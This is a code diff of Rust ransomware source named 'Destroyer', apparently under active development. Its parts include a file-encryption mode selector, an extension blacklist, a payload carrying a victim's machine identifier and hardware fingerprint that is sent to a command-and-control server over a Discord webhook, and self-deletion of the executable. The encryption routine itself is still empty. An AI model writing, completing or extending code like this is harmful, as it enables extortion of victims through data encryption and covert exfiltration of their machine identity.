@@ -5,21 +5,22 @@ mod pkg;
 use crate::c2::c2_manager::{C2, ExfilPayload};
 use crate::c2::discord::{DiscordWebhook , DiscordChannel};
 use crate::c2::fallback::Fallback;
+use std::os::windows::thread;
 // use fluxencrypt::{env, keys::private_key};
-use rand;
-use rust_code_obfuscator::obfuscate_string;
 use std::path::{Path, PathBuf};
+use std::time::Duration;
 use zeroize::Zeroize;
 // use fluxencrypt::{Config, HybridCipher, env};
 // use fluxencrypt::keys::{KeyPair, private_key, public_key};
 
+// the generated rust file in the build where the public obfuscated public key exist
 include!(concat!(env!("OUT_DIR"), "/rsa_pub.rs"));
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 enum EncryptionMode {
     Full,               // Encrypt the entire file.
-    PartialSmallChunks, // Partial (intermittent) encryption using small chunks.
-    PartialLargeChunks, // Partial (intermittent) encryption using large chunks.
+    PartialSmallChunks, // Partial encryption using small chunks.
+    PartialLargeChunks, // Partial encryption using large chunks.
     Invalid,
 }
 
@@ -49,81 +50,93 @@ impl EncryptionMode {
     // }
 }
 
-
+#[derive(Debug, Clone, PartialEq, Eq)]
 struct Destroyer {
     public_key: &'static str,
-    black_list_extensions: Vec<String>,
-    encrypted_key_path: PathBuf,
-    file_extension: String,
+    black_list_extensions: Vec<String>, // extension that the program will skip in encryption
+    encrypted_key_path: String, // path where we store the victim key to decrypt 
+    gen_file_extension: String, // the generated file extension after encrypting example : (encrypted_file.extension)
+    exfil_payload : ExfilPayload,
 }
 
 impl Destroyer {
-    fn new(public_key: &'static str, encrypted_key_path: PathBuf , file_extension: String) -> Result<Destroyer, String> {
-        Ok(Destroyer {
+    fn new(public_key: &'static str, encrypted_key_path: String , gen_file_extension: String) -> Destroyer {
+        Destroyer {
             public_key,
             black_list_extensions: pkg::black_list(),
             encrypted_key_path,
-            file_extension
-        })
+            gen_file_extension,
+            exfil_payload: ExfilPayload {
+                machine_identifier : pkg::random_hex(64),
+                machine_hardware_id : device_fingerprint::generate()
+            },
+        }
     }
 
     fn already_effected() -> bool {
         false
     }
 
-    fn self_removing() -> Result<(), String> {
-        let current_exe = std::env::current_exe().map_err(|e| format!("Cannot find current executable: {e}"))?;
-        std::fs::remove_file(&current_exe).map_err(|e| format!("Cannot remove executable: {e}"))?;
-        std::process::exit(1);
+    fn run(&self) {
+        if Destroyer::already_effected() {
+            Destroyer::self_removing();
+        }
+
+        self.send_to_c2();
+        Destroyer::self_removing();
     }
 
-    fn should_encrypt(path: &Path, blacklist: &[String]) -> bool {
+    fn self_removing() {
+        match self_replace::self_delete()  {
+            Ok(()) => std::process::exit(0),
+            Err(_) => std::process::exit(0)
+        };
+    }
+
+    fn should_encrypt(&self, path: &Path,) -> bool {
         let Some(ext) = path.extension().and_then(|e| e.to_str()) else {
-            return true; // no extension → treat as data file (optional)
+            return true; // no extension → treat as data file
         };
         let ext = format!(".{}", ext.to_lowercase());
-        !blacklist.iter().any(|b| b == &ext)
+        !self.black_list_extensions.iter().any(|b| b == &ext)
     }
 
-    fn encrypt(&self , file : PathBuf) -> Result<(), String> {
+    fn encrypt(&self , file: PathBuf) {
+        if self.should_encrypt(&file) {
 
-        Ok(())
+        }
     }
 
-    fn send_to_c2(
-        machine_identifier: String,
-        encryption_key_fingerprint: String,
-    ) -> Option<()> {
-        let mut payload = ExfilPayload {
-            machine_identifier,
-            encryption_key_fingerprint,
-        };
-
+    fn send_to_c2(&self) {
+        let mut payload = self.exfil_payload.clone();
         let mut c2 = C2::new();
         let mut url = pkg::webhook_url();
+
         if !url.is_empty() {
             c2 = c2.with(Box::new(DiscordChannel { url: url.clone() }));
         }
+
         if let Some(path) = pkg::fallback_path() {
             c2 = c2.fallback(Box::new(Fallback { path }));
         }
 
-        let result = c2.send(&payload);
+        let _ = c2.send(&payload);
 
         c2.destroy();
         payload.destroy();
         url.zeroize();
 
-        result
     }
 
 }
-fn main() -> Result<(), String> {
-    let public_key = rsa_public_key();
+fn main() {
+    let ransomeware = Destroyer::new(
+        rsa_public_key(),
+        "test".to_string(),
+        ".destroyer".to_string()
+    );
 
     
-
-    Destroyer::send_to_c2(pkg::random_hex(20), pkg::random_hex(20));
-    std::thread::sleep(std::time::Duration::from_secs(5));
-    Ok(())
+    ransomeware.run();
+    std::thread::sleep(Duration::from_secs(5));
 }
